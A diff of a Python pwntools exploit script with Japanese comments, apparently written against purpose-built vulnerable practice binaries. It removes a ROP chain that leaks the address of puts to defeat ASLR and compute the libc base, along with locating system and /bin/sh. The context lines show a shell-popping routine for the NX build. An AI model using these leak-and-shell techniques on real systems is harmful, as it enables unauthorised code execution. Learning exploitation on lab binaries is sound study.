@@ -75,52 +75,6 @@ def pop_shell():
     return True
 
 
-def _do_leak(mfd, elf, libc):
-    """1 段目チェーンを送って puts をリークし、libc ベースを返す。失敗時 None。"""
-    chain = flat(
-        b"A" * OFFSET,
-        p64(elf.sym["gadget_pop_rdi"]),
-        p64(elf.got["puts"]),     # rdi = &puts(GOT)
-        p64(elf.plt["puts"]),     # puts(&puts) → libc 上の puts の実アドレスを出力
-        p64(elf.sym["main"]),     # main へ戻る(※ NX 版では read stager に置き換える)
-    )
-    os.write(mfd, chain + b"\n")
-    time.sleep(0.2)
-    os.write(mfd, b"\x04")        # EOF → ループ脱出 → チェーン発火
-    data = read_for(mfd, 0.6)
-    idx = data.find(b"\n")        # エコー行の終端。直後 6 バイトがリーク
-    if idx < 0 or len(data) < idx + 7:
-        return None
-    val = u64(data[idx + 1:idx + 7].ljust(8, b"\x00"))
-    base = val - libc.sym["puts"]
-    return base if (base & 0xFFF == 0 and base > 0x1000000000) else None
-
-
-# ====================================================================
-# 突破口 B: puts で libc アドレスをリーク(ASLR 有効のまま)
-# ====================================================================
-def leak_libc():
-    elf = ELF(binary("hello_vuln_aslr"), checksec=False)
-    libc = elf.libc
-    mfd, sfd = pty.openpty()
-    set_tty_canonical(sfd)
-    p = subprocess.Popen(["./hello_vuln_aslr"], stdin=sfd, stdout=sfd, stderr=sfd,
-                         close_fds=True)
-    os.close(sfd)
-    base = _do_leak(mfd, elf, libc)
-    p.kill()
-    if base is None:
-        log.error("リークに失敗しました")
-        return False
-    log.success("libc base   = %#x  (page-aligned: %s)", base, base & 0xFFF == 0)
-    log.info("→ system=%#x, /bin/sh=%#x",
-             base + libc.sym["system"], base + next(libc.search(b"/bin/sh\x00")))
-    return True
-
-
-# ====================================================================
-# 突破口 C: NX + ASLR 両有効のまま対話シェル
-# ====================================================================
 def pop_shell_nx(retries=12):
     elf = ELF(binary("hello_vuln_nx"), checksec=False)
     # elf.libc はホストの ldd に頼るので、クロスビルドしたバイナリでは解決できない
